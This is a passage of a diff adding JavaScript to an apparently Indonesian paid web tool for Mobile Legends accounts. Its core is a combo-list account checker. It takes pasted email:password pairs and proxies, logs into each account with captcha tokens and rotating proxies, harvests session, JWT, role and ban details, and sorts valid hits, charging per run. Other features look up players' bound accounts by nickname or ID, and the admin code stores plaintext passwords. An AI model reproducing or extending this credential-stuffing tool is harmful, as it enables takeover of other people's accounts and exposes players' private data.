+                        'x-api-key': API_KEY
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) return null;
+                
+                return await response.json();
+                
+            } catch (error) {
+                return null;
+            }
+        }
+
+        async function getBanInfo(jwt, token, proxy) {
+            try {
+                const payload = {
+                    jwt: jwt,
+                    proxy: proxy
+                };
+                if (token) payload.token = token;
+                
+                const response = await fetch(`${BAN_V2_API}`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) return null;
+                
+                return await response.json();
+                
+            } catch (error) {
+                return null;
+            }
+        }
+
+        // Main Checker Function
+        async function processCheckerAccount(email, pass, proxy, captcha) {
+            const accountInfo = {
+                email: email,
+                password: pass,
+                valid: false,
+                banned: false,
+                guid: null,
+                session: null,
+                jwt: null,
+                token: null,
+                v2l_info: null,
+                lookup_info: [],
+                ban_info: null,
+                role_info: [],
+                error: null
+            };
+            
+            try {
+                addCheckerLog(` Logging in: ${email}`);
+                
+                const loginResult = await checkLogin(email, pass, proxy, captcha);
+                
+                if (!loginResult.success) {
+                    accountInfo.error = loginResult.error || 'Login failed';
+                    addCheckerLog(` INVALID: ${email} - ${accountInfo.error}`, 'invalid');
+                    return { status: 'invalid', account: accountInfo };
+                }
+                
+                const guid = loginResult.guid;
+                const session = loginResult.session;
+                
+                if (!guid || !session) {
+                    accountInfo.error = 'No GUID/Session';
+                    addCheckerLog(` INVALID: ${email} - ${accountInfo.error}`, 'invalid');
+                    return { status: 'invalid', account: accountInfo };
+                }
+                
+                accountInfo.guid = guid;
+                accountInfo.session = session;
+                
+                addCheckerLog(` Getting JWT for: ${email}`, 'info');
+                const jwtData = await getJwt(guid, session, proxy);
+                if (jwtData && jwtData.status === 0) {
+                    accountInfo.jwt = jwtData.jwt;
+                    accountInfo.token = jwtData.token;
+                }
+                
+                addCheckerLog(` Getting V2L info for: ${email}`, 'info');
+                const v2lInfo = await getV2lInfo(guid, session, "and");
+                if (v2lInfo && v2lInfo.status === 0) {
+                    accountInfo.v2l_info = v2lInfo.data || {};
+                    
+                    const v2lData = v2lInfo.data || {};
+                    let roles = [];
+                    
+                    if (v2lData.roles) {
+                        if (Array.isArray(v2lData.roles)) {
+                            roles = v2lData.roles;
+                        } else if (typeof v2lData.roles === 'object') {
+                            roles = [v2lData.roles];
+                        }
+                    }
+                    
+                    if (v2lData.role_id || v2lData.roleId) {
+                        roles.push(v2lData);
+                    }
+                    
+                    for (const role of roles) {
+                        if (typeof role === 'object') {
+                            const roleId = role.role_id || role.roleId;
+                            const zoneId = role.zone_id || role.zoneId;
+                            
+                            if (roleId && zoneId) {
+                                accountInfo.role_info.push({
+                                    role_id: String(roleId),
+                                    zone_id: String(zoneId),
+                                    role_name: role.nickname || role.roleName,
+                                    role_level: role.level || role.roleLevel
+                                });
+                                
+                                addCheckerLog(` Getting lookup for role ${roleId} (${zoneId})`, 'info');
+                                const lookupResult = await getLookupInfo(roleId, zoneId);
+                                
+                                if (lookupResult) {
+                                    accountInfo.lookup_info.push({
+                                        role_id: roleId,
+                                        zone_id: zoneId,
+                                        data: lookupResult.data || {},
+                                        status: lookupResult.status,
+                                        message: lookupResult.message
+                                    });
+                                }
+                            }
+                        }
+                    }
+                }
+                
+                if (accountInfo.jwt) {
+                    addCheckerLog(` Checking ban status for: ${email}`, 'info');
+                    const banInfo = await getBanInfo(accountInfo.jwt, accountInfo.token, proxy);
+                    if (banInfo && banInfo.status === 0) {
+                        accountInfo.ban_info = banInfo.data || {};
+                        const banData = banInfo.data || {};
+                        accountInfo.banned = banData.is_banned || banData.banned || false;
+                    }
+                }
+                
+                accountInfo.valid = true;
+                addCheckerLog(` VALID: ${email}`, 'valid');
+                
+                const preview = document.getElementById('checker-preview');
+                if (preview) {
+                    const formatted = formatCheckerAccount(accountInfo);
+                    if (formatted.trim().split('\n').length > 2) {
+                        preview.innerHTML = `<pre style="font-family: 'JetBrains Mono', monospace; font-size: 0.7rem; color: #00ff88;">${formatted}</pre>`;
+                    } else {
+                        preview.innerHTML = `<pre style="font-family: 'JetBrains Mono', monospace; font-size: 0.7rem; color: #ff4444;">${formatted}</pre>`;
+                    }
+                }
+                
+                return { status: 'valid', account: accountInfo };
+                
+            } catch (error) {
+                accountInfo.error = error.message;
+                addCheckerLog(` ERROR: ${email} - ${error.message}`, 'gagal');
+                return { status: 'error', account: accountInfo };
+            }
+        }
+
+        async function startChecker() {
+            if (checkerActive) return;
+            if (!currentUser) return showAlert('Login dulu!', 'error');
+            if (currentUser.isBlocked) return showAlert('Akun diblokir!', 'error');
+            
+            const combo = document.getElementById('checker-combo-paste')?.value.trim() || '';
+            const proxy = document.getElementById('checker-proxy-paste')?.value.trim() || '';
+            checkerCombo = combo.split('\n').filter(l => l.includes(':'));
+            checkerProxy = proxy.split('\n').filter(l => l.trim());
+            
+            if (checkerCombo.length > MAX_ACCOUNTS) return showAlert(`Max ${MAX_ACCOUNTS} akun!`, 'error');
+            if (!checkerCombo.length) return showAlert('Masukkan combo list!', 'error');
+            if (!checkerProxy.length) return showAlert('Masukkan proxy list!', 'error');
+            
+            // Cek saldo
+            if (!currentUser.isAdmin && !currentUser.isVIP) {
+                if ((currentUser.balance || 0) < CHECKER_PRICE) {
+                    return showAlert(`Saldo tidak cukup! Harga: Rp${CHECKER_PRICE.toLocaleString()}`, 'error');
+                }
+            }
+            
+            // Reset
+            checkerStats = { valid: 0, invalid: 0, retry: 0, gagal: 0 };
+            checkerResults = { valid: [], invalid: [], retry: [], gagal: [] };
+            updateCheckerStats();
+            
+            const preview = document.getElementById('checker-preview');
+            if (preview) preview.innerHTML = 'Checking in progress...';
+            
+            checkerActive = true;
+            const startBtn = document.getElementById('checker-start-btn');
+            if (startBtn) {
+                startBtn.disabled = true;
+                startBtn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> CHECKING...';
+            }
+            
+            addCheckerLog(` Start: ${checkerCombo.length} accounts, ${checkerProxy.length} proxies`);
+            
+            let processed = 0;
+            
+            for (let i = 0; i < checkerCombo.length; i++) {
+                const [email, pass] = checkerCombo[i].split(':');
+                const proxy = checkerProxy[i % checkerProxy.length];
+                
+                // Captcha manual
+                if (i >= captchaTokens.length) {
+                    addCheckerLog(` No captcha token for ${email}, skipping`, 'gagal');
+                    checkerStats.gagal++;
+                    processed++;
+                    if (processed % 5 === 0) updateCheckerStats();
+                    continue;
+                }
+                
+                const captcha = captchaTokens[i];
+                
+                try {
+                    const res = await processCheckerAccount(email, pass, proxy, captcha);
+                    if (res.status === 'valid') {
+                        checkerStats.valid++;
+                        checkerResults.valid.push(res.account);
+                    } else {
+                        checkerStats.invalid++;
+                        checkerResults.invalid.push(res.account);
+                    }
+                } catch(e) {
+                    checkerStats.gagal++;
+                    addCheckerLog(` ERROR: ${email} - ${e.message}`, 'gagal');
+                }
+                
+                processed++;
+                if (processed % 5 === 0) updateCheckerStats();
+            }
+            
+            updateCheckerStats();
+            
+            // Deduct balance
+            if (!currentUser.isAdmin && !currentUser.isVIP) {
+                currentUser.balance -= CHECKER_PRICE;
+                await saveUserToFirebase();
+                updateUserInfo();
+            }
+            
+            // Preview
+            if (preview) {
+                if (checkerResults.valid.length > 0) {
+                    const formatted = formatCheckerAccount(checkerResults.valid[0]);
+                    preview.innerHTML = `<pre style="font-family: 'JetBrains Mono', monospace; font-size: 0.7rem; color: #00ff88;">${formatted}</pre><p style="color:#fff;">... dan ${checkerResults.valid.length - 1} akun valid lainnya.</p>`;
+                } else if (checkerResults.invalid.length > 0) {
+                    const formatted = formatCheckerAccount(checkerResults.invalid[0]);
+                    preview.innerHTML = `<pre style="font-family: 'JetBrains Mono', monospace; font-size: 0.7rem; color: #ff4444;">${formatted}</pre><p style="color:#fff;">... dan ${checkerResults.invalid.length - 1} akun invalid lainnya.</p>`;
+                }
+            }
+            
+            // Save stats
+            const stats = await firebaseRequest('GET', 'checker_stats') || { total: 0, valid: 0, invalid: 0, gagal: 0 };
+            stats.total += checkerCombo.length;
+            stats.valid += checkerStats.valid;
+            stats.invalid += checkerStats.invalid;
+            stats.gagal += checkerStats.gagal;
+            await firebaseRequest('PUT', 'checker_stats', stats);
+            
+            checkerActive = false;
+            if (startBtn) {
+                startBtn.disabled = false;
+                startBtn.innerHTML = '<i class="fa-solid fa-play"></i> MULAI CHECKING (Rp20.000)';
+            }
+            addCheckerLog(` Selesai! Valid: ${checkerStats.valid}, Invalid: ${checkerStats.invalid}, Gagal: ${checkerStats.gagal}`, 'valid');
+        }
+
+        // ==================== PROCESS CHECK (LOOKUP) ====================
+        function extractDaysInactive(lastLogin) {
+            if (!lastLogin) return 0;
+            const match = lastLogin.match(/(\d+)d/);
+            return match ? parseInt(match[1]) : 0;
+        }
+
+        function formatBanResult(data) {
+            const lastLogin = data.last_login || '';
+            const daysInactive = extractDaysInactive(lastLogin);
+            const isBanned = daysInactive >= 7;
+            
+            let html = `<div class="result-profile"><div class="name">${data.name || 'N/A'}</div><div class="id">${data.role_id} (${data.zone_id})</div></div>`;
+            html += `<div class="info-item"><span class="label">Level</span><span class="value">${data.level || 0}</span></div>`;
+            html += `<div class="info-item"><span class="label">Hero</span><span class="value">${data.hero_count || 0}</span></div>`;
+            html += `<div class="info-item"><span class="label">Skin</span><span class="value">${data.skin_count || 0}</span></div>`;
+            html += `<div class="info-item"><span class="label">Win Rate</span><span class="value">${data.overall_win_rate || '0%'}</span></div>`;
+            html += `<div class="info-item"><span class="label">Rank</span><span class="value">${data.current_tier || 'N/A'}</span></div>`;
+            html += `<div class="info-item"><span class="label">Max Rank</span><span class="value">${data.max_tier || 'N/A'}</span></div>`;
+            html += `<div class="info-item"><span class="label">Created</span><span class="value">${data.ttl || 'N/A'}</span></div>`;
+            html += `<div class="info-item"><span class="label">Last Login</span><span class="value">${lastLogin}</span></div>`;
+            html += `<div class="info-item"><span class="label">Tidak Aktif</span><span class="value">${daysInactive} hari</span></div>`;
+            html += `<div class="info-item"><span class="label">Status Ban</span><span class="value ${isBanned ? 'banned-status' : 'active-status'}">${isBanned ? ' BANNED' : ' AKTIF'}</span></div>`;
+            if (isBanned) html += `<div class="info-item"><span class="label">Alasan</span><span class="value">Tidak aktif > 7 hari</span></div>`;
+            
+            if (data.top_3_hero_details) {
+                html += '<h4 style="color:#ffaa00;margin:15px 0 10px;"> TOP HERO</h4>';
+                data.top_3_hero_details.forEach((h, i) => {
+                    html += `<div class="info-item"><span class="label">${i + 1}. ${h.hero}</span><span class="value">${h.matches}M | ${h.win_rate}</span></div>`;
+                });
+            }
+            return html;
+        }
+
+        async function processCheck() {
+            if (!currentUser) return showAlert('Login dulu!', 'error');
+            if (currentUser.isBlocked) return showAlert('Akun diblokir karena spam!', 'error');
+            if (!currentFeature) return showAlert('Pilih fitur!', 'error');
+            if (featureStatus[currentFeature] === false) return showAlert('Fitur dinonaktifkan admin!', 'error');
+            
+            const feat = FEATURES.find(f => f.id === currentFeature);
+            const price = feat?.price || 1500;
+            
+            if (!currentUser.isAdmin && !currentUser.isVIP && (currentUser.balance || 0) < price) {
+                return showAlert(`Saldo kurang! Rp${price.toLocaleString()}`, 'error');
+            }
+            
+            const loading = document.getElementById('loading');
+            const resultSection = document.getElementById('result-section');
+            const copyBtn = document.getElementById('copyResultBtn');
+            
+            if (loading) loading.classList.add('show');
+            if (resultSection) resultSection.classList.remove('show');
+            if (copyBtn) copyBtn.style.display = 'none';
+            
+            try {
+                let res, html;
+                
+                if (currentFeature === 'ban_v2') {
+                    const jwt = document.getElementById('jwt_token')?.value.trim() || '';
+                    const token = document.getElementById('ban_token')?.value.trim() || '';
+                    const proxy = document.getElementById('proxy')?.value.trim() || '';
+                    if (!jwt) throw new Error('JWT wajib');
+                    const r = await fetch(BAN_V2_API, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json', 'x-api-key': API_KEY },
+                        body: JSON.stringify({ jwt, token, proxy })
+                    });
+                    res = await r.json();
+                    html = `<pre style="font-size:0.7rem">${JSON.stringify(res, null, 2)}</pre>`;
+                    
+                } else if (currentFeature === 'v2l') {
+                    const guid = document.getElementById('guid')?.value.trim() || '';
+                    const ses = document.getElementById('session')?.value.trim() || '';
+                    if (!guid || !ses) throw new Error('GUID & Session wajib');
+                    const r = await fetch(V2L_API, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json', 'x-api-key': API_KEY },
+                        body: JSON.stringify({ guid, session: ses, type: v2lType })
+                    });
+                    res = await r.json();
+                    html = `<pre style="font-size:0.7rem">${JSON.stringify(res, null, 2)}</pre>`;
+                    
+                } else if (currentFeature === 'find' || currentFeature === 'ban_v3') {
+                    const nick = document.getElementById('find_nickname')?.value.trim() || '';
+                    if (!nick) throw new Error('Nickname wajib');
+                    const r = await fetch(LOOKUP_BIND_API, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json', 'x-api-key': API_KEY },
+                        body: JSON.stringify({ name: nick, role_id: 'null', type: 'find' })
+                    });
+                    res = await r.json();
+                    if (res.status !== 0) throw new Error(res.message);
+                    html = '<div>';
+                    (res.data || []).forEach(a => {
+                        const lastLogin = a.last_login || '';
+                        const daysInactive = extractDaysInactive(lastLogin);
+                        const isBanned = currentFeature === 'ban_v3' ? daysInactive >= 7 : false;
+                        html += `<div style="background:rgba(255,255,255,0.1);padding:12px;border-radius:16px;margin:4px 0">
+                            <div style="display:flex;justify-content:space-between">
+                                <b>${a.name || 'N/A'}</b>
+                                ${currentFeature === 'ban_v3' ? `<span style="color:${isBanned ? '#ff4444' : '#00ff88'}">${isBanned ? ' BANNED' : ' AKTIF'}</span>` : ''}
+                            </div>
+                            <div>${a.role_id} (${a.zone_id})</div>
+                            <div>Level ${a.level || 0} | ${a.current_tier || 'N/A'}</div>
+                            <div style="font-size:0.7rem">Last: ${lastLogin}</div>
+                            ${currentFeature === 'ban_v3' ? `<div>Tidak aktif: ${daysInactive} hari</div>` : ''}
+                        </div>`;
+                    });
+                    html += '</div>';
+                    
+                } else if (currentFeature === 'bind') {
+                    const rid = document.getElementById('role_id')?.value.trim() || '';
+                    const zid = document.getElementById('zone_id')?.value.trim() || '0';
+                    if (!rid || !/^\d+$/.test(rid)) throw new Error('Role ID angka');
+                    const r = await fetch(LOOKUP_BIND_API, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json', 'x-api-key': API_KEY },
+                        body: JSON.stringify({ role_id: rid, zone_id: zid, type: 'bind' })
+                    });
+                    res = await r.json();
+                    if (res.status !== 0) throw new Error(res.message);
+                    const d = res.data;
+                    html = `<div class="result-profile"><div class="name">${d.name || 'N/A'}</div><div class="id">${rid} (${zid})</div></div>`;
+                    html += `<div class="info-item"><span class="label">Total Bind</span><span class="value">${(d.bind_accounts || []).length}</span></div>`;
+                    (d.bind_accounts || []).forEach(b => {
+                        html += `<div class="info-item"><span class="label">${b.platform || 'Unknown'}</span><span class="value">${b.details || '-'}</span></div>`;
+                    });
+                    
+                } else {
+                    const rid = document.getElementById('role_id')?.value.trim() || '';
+                    const zid = document.getElementById('zone_id')?.value.trim() || '0';
+                    if (!rid || !/^\d+$/.test(rid)) throw new Error('Role ID angka');
+                    const r = await fetch(LOOKUP_BIND_API, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json', 'x-api-key': API_KEY },
+                        body: JSON.stringify({ role_id: rid, zone_id: zid, type: 'lookup' })
+                    });
+                    res = await r.json();
+                    if (res.status !== 0) throw new Error(res.message);
+                    const d = res.data;
+                    
+                    if (currentFeature === 'ban' || currentFeature === 'ban_v1') {
+                        html = formatBanResult(d);
+                    } else {
+                        html = `<div class="result-profile"><div class="name">${d.name || 'N/A'}</div><div class="id">${rid} (${zid})</div></div>`;
+                        html += `<div class="info-item"><span class="label">Level</span><span class="value">${d.level || 0}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Hero</span><span class="value">${d.hero_count || 0}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Skin</span><span class="value">${d.skin_count || 0}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Win Rate</span><span class="value">${d.overall_win_rate || '0%'}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Rank</span><span class="value">${d.current_tier || 'N/A'}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Max Rank</span><span class="value">${d.max_tier || 'N/A'}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Created</span><span class="value">${d.ttl || 'N/A'}</span></div>`;
+                        html += `<div class="info-item"><span class="label">Last Login</span><span class="value">${d.last_login || 'N/A'}</span></div>`;
+                        
+                        if (d.top_3_hero_details) {
+                            html += '<h4 style="color:#ffaa00;margin:15px 0 10px;"> TOP HERO</h4>';
+                            d.top_3_hero_details.forEach((h, i) => {
+                                html += `<div class="info-item"><span class="label">${i + 1}. ${h.hero}</span><span class="value">${h.matches}M | ${h.win_rate}</span></div>`;
+                            });
+                        }
+                    }
+                }
+                
+                // Deduct balance
+                if (!currentUser.isAdmin && !currentUser.isVIP) {
+                    currentUser.balance -= price;
+                    await saveUserToFirebase();
+                }
+                
+                // History
+                checkHistory.unshift({
+                    feature: currentFeature,
+                    time: new Date().toLocaleString(),
+                    result: html.substring(0, 200)
+                });
+                if (checkHistory.length > 20) checkHistory.pop();
+                localStorage.setItem('history', JSON.stringify(checkHistory));
+                
+                const resultContent = document.getElementById('result-content');
+                if (resultContent) resultContent.innerHTML = html;
+                if (copyBtn) copyBtn.style.display = 'block';
+                if (resultSection) resultSection.classList.add('show');
+                updateUserInfo();
+                
+            } catch(e) {
+                showAlert(e.message, 'error');
+            } finally {
+                if (loading) loading.classList.remove('show');
+            }
+        }
+
+        // ==================== ADMIN FUNCTIONS ====================
+        async function loadAdminDashboard() {
+            if (!currentUser?.isAdmin) return;
+            
+            try {
+                const users = await firebaseRequest('GET', 'users');
+                const history = await firebaseRequest('GET', 'history');
+                const spam = await firebaseRequest('GET', 'stats/spam') || { total: 0, banned: 0 };
+                const checker = await firebaseRequest('GET', 'checker_stats') || { total: 0, valid: 0, invalid: 0, gagal: 0 };
+                
+                let totalUsers = 0, revenue = 0, on = 0, off = 0, userHtml = '';
+                
+                if (users) {
+                    totalUsers = Object.keys(users).length;
+                    Object.values(users).forEach(u => {
+                        if (u.settings?.featureStatus) {
+                            Object.values(u.settings.featureStatus).forEach(s => s ? on++ : off++);
+                        }
+                        if (u.history) revenue += Object.keys(u.history).length * 1500;
+                        if (u.checker_history) revenue += Object.keys(u.checker_history).length * CHECKER_PRICE;
+                        
+                        const blocked = u.isBlocked ? 'blocked' : '';
+                        const spamCount = u.spamCount || 0;
+                        userHtml += `<div class="admin-user-item ${blocked}">
+                            <div class="admin-user-info">
+                                <span class="admin-username">${u.username}</span>
+                                <span class="admin-balance">Rp${(u.balance || 0).toLocaleString()}</span>
+                                ${spamCount ? `<span class="spam-count">Spam:${spamCount}</span>` : ''}
+                            </div>
+                            <div class="admin-user-role ${u.isAdmin ? 'admin' : (blocked ? 'blocked' : '')}">
+                                ${u.isAdmin ? 'ADMIN' : (blocked ? 'BLOCKED' : 'MEMBER')}
+                            </div>
+                            <div class="admin-user-actions">
+                                ${!u.isAdmin ? `
+                                    ${blocked ?
+                                        `<div class="admin-action-btn" onclick="unblockUser('${u.username}')" title="Unblock"><i class="fa-solid fa-check"></i></div>` :
+                                        `<div class="admin-action-btn" onclick="blockUser('${u.username}')" title="Block"><i class="fa-solid fa-ban"></i></div>`
+                                    }
+                                ` : ''}
+                            </div>
+                        </div>`;
+                    });
+                }
+                
+                // Update UI
+                const adminTotalUsers = document.getElementById('adminTotalUsers');
+                const adminTotalUsage = document.getElementById('adminTotalUsage');
+                const adminTotalOn = document.getElementById('adminTotalOn');
+                const adminTotalOff = document.getElementById('adminTotalOff');
+                const adminTotalRevenue = document.getElementById('adminTotalRevenue');
+                const adminTotalChecker = document.getElementById('adminTotalChecker');
+                const adminTotalValid = document.getElementById('adminTotalValid');
+                const adminTotalInvalid = document.getElementById('adminTotalInvalid');
+                const adminTotalGagal = document.getElementById('adminTotalGagal');
+                const totalSpam = document.getElementById('totalSpam');
+                const totalBanned = document.getElementById('totalBanned');
+                const adminUserList = document.getElementById('adminUserList');
+                
+                if (adminTotalUsers) adminTotalUsers.innerHTML = totalUsers;
+                if (adminTotalUsage) adminTotalUsage.innerHTML = history ? Object.keys(history).length : 0;
+                if (adminTotalOn) adminTotalOn.innerHTML = on;
+                if (adminTotalOff) adminTotalOff.innerHTML = off;
+                if (adminTotalRevenue) adminTotalRevenue.innerHTML = `Rp${revenue.toLocaleString()}`;
+                if (adminTotalChecker) adminTotalChecker.innerHTML = checker.total || 0;
+                if (adminTotalValid) adminTotalValid.innerHTML = checker.valid || 0;
+                if (adminTotalInvalid) adminTotalInvalid.innerHTML = checker.invalid || 0;
+                if (adminTotalGagal) adminTotalGagal.innerHTML = checker.gagal || 0;
+                if (totalSpam) totalSpam.innerHTML = spam.total || 0;
+                if (totalBanned) totalBanned.innerHTML = spam.banned || 0;
+                if (adminUserList) adminUserList.innerHTML = userHtml || '<div style="text-align:center;color:#fff;padding:20px">Tidak ada user</div>';
+                
+                // Load feature list for admin
+                loadAdminFeatureList();
+                
+            } catch(e) {
+                console.error('Admin dashboard error:', e);
+            }
+        }
+
+        function loadAdminFeatureList() {
+            const featureList = document.getElementById('adminFeatureList');
+            if (!featureList) return;
+            
+            let html = '';
+            FEATURES.forEach(f => {
+                const active = featureStatus[f.id] !== false;
+                html += `<div style="display:flex;justify-content:space-between;align-items:center;background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:20px;padding:12px;margin-bottom:8px">
+                    <div><i class="fa-solid ${f.icon}" style="color:#fff;width:24px"></i> ${f.name}</div>
+                    <div style="display:flex;align-items:center;gap:10px">
+                        <span style="color:#ffaa00">Rp${f.price.toLocaleString()}</span>
+                        <div class="toggle-switch" onclick="toggleFeature('${f.id}')" id="admin-toggle-${f.id}" style="width:44px;height:22px;background:${active ? '#fff' : 'rgba(255,255,255,0.2)'};border:2px solid #fff;border-radius:20px;position:relative;cursor:pointer">
+                            <div style="width:16px;height:16px;background:#0066ff;border-radius:50%;position:absolute;top:1px;left:${active ? '24px' : '2px'};transition:0.2s"></div>
+                        </div>
+                    </div>
+                </div>`;
+            });
+            featureList.innerHTML = html;
+        }
+
+        function toggleFeature(f) {
+            featureStatus[f] = !featureStatus[f];
+            
+            // Update regular toggle
+            const toggle = document.getElementById(`admin-toggle-${f}`);
+            if (toggle) {
+                toggle.style.background = featureStatus[f] ? '#fff' : 'rgba(255,255,255,0.2)';
+                const div = toggle.querySelector('div');
+                if (div) div.style.left = featureStatus[f] ? '24px' : '2px';
+            }
+            
+            // Update menu card
+            const card = document.getElementById(`menu-${f}`);
+            if (card) card.classList.toggle('disabled-feature', !featureStatus[f]);
+        }
+
+        function showAdminDashboard() {
+            if (!currentUser?.isAdmin) {
+                showAlert('Akses ditolak! Hanya untuk BABAL', 'error');
+                return;
+            }
+            loadAdminDashboard();
+            const modal = document.getElementById('adminDashboardModal');
+            if (modal) modal.classList.add('show');
+            toggleSidebar();
+        }
+
+        async function blockUser(u) {
+            if (!currentUser?.isAdmin) return;
+            if (!confirm(`Blokir ${u}?`)) return;
+            const user = await firebaseRequest('GET', `users/${u}`);
+            if (user) {
+                user.isBlocked = true;
+                user.blockExpiry = new Date(2099, 11, 31).toISOString();
+                await firebaseRequest('PUT', `users/${u}`, user);
+                loadAdminDashboard();
+                showAlert(`User ${u} diblokir`, 'success');
+            }
+        }
+
+        async function unblockUser(u) {
+            if (!currentUser?.isAdmin) return;
+            const user = await firebaseRequest('GET', `users/${u}`);
+            if (user) {
+                user.isBlocked = false;
+                user.blockExpiry = null;
+                user.spamCount = 0;
+                await firebaseRequest('PUT', `users/${u}`, user);
+                loadAdminDashboard();
+                showAlert(`User ${u} dibuka blokirnya`, 'success');
+            }
+        }
+
+        async function adminSendBalance() {
+            if (!currentUser?.isAdmin) return;
+            const u = document.getElementById('adminTargetUsername')?.value.trim() || '';
+            const a = parseInt(document.getElementById('adminSendAmount')?.value || '0');
+            if (!u || !a) return showAlert('Isi semua!', 'error');
+            if (a < 1000) return showAlert('Minimal Rp1.000!', 'error');
+            const user = await firebaseRequest('GET', `users/${u}`);
+            if (!user) return showAlert('User tidak ada!', 'error');
+            user.balance = (user.balance || 0) + a;
+            await firebaseRequest('PUT', `users/${u}`, user);
+            showAlert(`Rp${a.toLocaleString()} terkirim ke ${u}`, 'success');
+            const target = document.getElementById('adminTargetUsername');
+            const amount = document.getElementById('adminSendAmount');
+            if (target) target.value = '';
+            if (amount) amount.value = '';
+            loadAdminDashboard();
+        }
+
+        async function createNewAdmin() {
+            if (!currentUser?.isAdmin) return;
+            const u = document.getElementById('newAdminUsername')?.value.trim() || '';
+            const p = document.getElementById('newAdminPassword')?.value.trim() || '';
+            if (!u || !p) return showAlert('Isi semua!', 'error');
+            if (p.length < 4) return showAlert('Password min 4 karakter!', 'error');
+            
+            const exist = await firebaseRequest('GET', `users/${u}`);
+            if (exist) return showAlert('Username sudah ada!', 'error');
+            
+            const newUser = {
+                username: u, 
+                password: p, 
+                balance: 999999999, 
+                isVIP: true, 
+                isAdmin: true,
+                isBlocked: false, 
+                vipExpiry: new Date(2099, 11, 31).toISOString(),
+                createdAt: new Date().toISOString(),
+                settings: { webName: 'iBallFlyy', featureStatus: {} }
+            };
+            FEATURES.forEach(f => newUser.settings.featureStatus[f.id] = true);
+            await firebaseRequest('PUT', `users/${u}`, newUser);
+            showAlert(`Admin ${u} berhasil dibuat!`, 'success');
+            const username = document.getElementById('newAdminUsername');
+            const password = document.getElementById('newAdminPassword');
+            if (username) username.value = '';
+            if (password) password.value = '';
+            loadAdminDashboard();
+        }
+
+        function saveSpamSettings() {
+            if (!currentUser?.isAdmin) return;
+            const limit = document.getElementById('spamLimit');
+            const duration = document.getElementById('spamBanDuration');
+            const l = parseInt(limit?.value || '5');
+            const d = parseInt(duration?.value || '5');
+            if (l < 1 || d < 1) return showAlert('Minimal 1', 'error');
+            SPAM_LIMIT = l;
+            SPAM_BLOCK_DURATION = d;
+            showAlert(` Spam settings saved! Limit:${l}/menit, Blokir:${d} menit`, 'success');
+        }
+
+        async function saveCustomization() {
+            if (!currentUser?.isAdmin) return;
+            const name = document.getElementById('webNameInput')?.value.trim() || 'iBallFlyy';
+            if (!currentUser.settings) currentUser.settings = {};
+            currentUser.settings.webName = name;
+            currentUser.settings.featureStatus = featureStatus;
+            
+            // Simpan ke Firebase
+            await firebaseRequest('PUT', `users/${currentUser.username}`, currentUser);
+            
+            // Update UI
+            const webTitle = document.getElementById('webTitle');
+            const webSubtitle = document.getElementById('webSubtitle');
+            const loadingLogo = document.getElementById('loadingLogo');
+            const loginWebName = document.getElementById('loginWebName');
+            
+            if (webTitle) webTitle.innerHTML = `${name} TOOLS`;
+            if (webSubtitle) webSubtitle.innerHTML = `TOOLS ${name} MLBB`;
+            if (loadingLogo) loadingLogo.innerHTML = name;
+            if (loginWebName) loginWebName.innerHTML = name;
+            
+            showAlert('Pengaturan disimpan!', 'success');
+        }
+
+        // ==================== DEPOSIT ====================
+        function showDepositModal() {
+            const modal = document.getElementById('depositModal');
+            if (modal) modal.classList.add('show');
+            toggleSidebar();
+        }
+
+        function selectDeposit(a) {
+            document.querySelectorAll('.deposit-card').forEach(c => c.classList.remove('selected'));
+            if (event.currentTarget) event.currentTarget.classList.add('selected');
+            selectedDeposit = a;
+            const btn = document.getElementById('depositBtn');
+            if (btn) btn.disabled = false;
+        }
+
+        function confirmDeposit() {
+            if (!selectedDeposit || !currentUser) return;
+            const msg = `Halo admin, saya ingin deposit saldo sebesar Rp${selectedDeposit.toLocaleString()}\nUsername: ${currentUser.username}`;
+            window.open(`https://wa.me/6283152491718?text=${encodeURIComponent(msg)}`, '_blank');
+            setTimeout(() => {
+                selectedDeposit = 0;
+                document.querySelectorAll('.deposit-card').forEach(c => c.classList.remove('selected'));
+                const btn = document.getElementById('depositBtn');
+                if (btn) btn.disabled = true;
+                closeModal('depositModal');
+            }, 3000);
+        }
+
+        // ==================== MODAL ====================
+        function toggleSidebar() {
+            const sidebar = document.getElementById('sidebar');
+            const overlay = document.getElementById('sidebarOverlay');
+            if (sidebar) sidebar.classList.toggle('open');
+            if (overlay) overlay.classList.toggle('show');
+        }
+
+        function showHistory() {
+            const historyContent = document.getElementById('historyContent');
+            if (!historyContent) return;
+            
+            let html = '';
+            if (!checkHistory.length) html = '<div style="text-align:center;padding:30px;color:#fff">Belum ada history</div>';
+            else checkHistory.forEach((h, i) => {
+                html += `<div class="history-item" onclick="alert(\`${h.result}\`)" style="cursor:pointer;background:rgba(255,255,255,0.1);border:2px solid rgba(255,255,255,0.2);border-radius:18px;padding:12px;margin-bottom:8px">
+                    <div class="feature" style="display:flex;justify-content:space-between;color:#fff">${h.feature} <i class="fa-solid fa-chevron-right"></i></div>
+                    <div class="id" style="color:#ffaa00">${h.time}</div>
+                </div>`;
+            });
+            historyContent.innerHTML = html;
+            const modal = document.getElementById('historyModal');
+            if (modal) modal.classList.add('show');
+            toggleSidebar();
+        }
+
+        function showTutorial() {
+            const modal = document.getElementById('tutorialModal');
+            if (modal) modal.classList.add('show');
+        }
+
+        function closeModal(id) {
+            const modal = document.getElementById(id);
+            if (modal) modal.classList.remove('show');
+        }
+
+        // ==================== HELPER ====================
+        function setV2LType(t) {
+            v2lType = t;
+            const typeAnd = document.getElementById('type-and');
+            const typeIos = document.getElementById('type-ios');
+            if (typeAnd) typeAnd.classList.toggle('active', t === 'and');
+            if (typeIos) typeIos.classList.toggle('active', t === 'ios');
+        }
+
+        function copyResult() {
+            const result = document.getElementById('result-content');
+            if (!result) return;
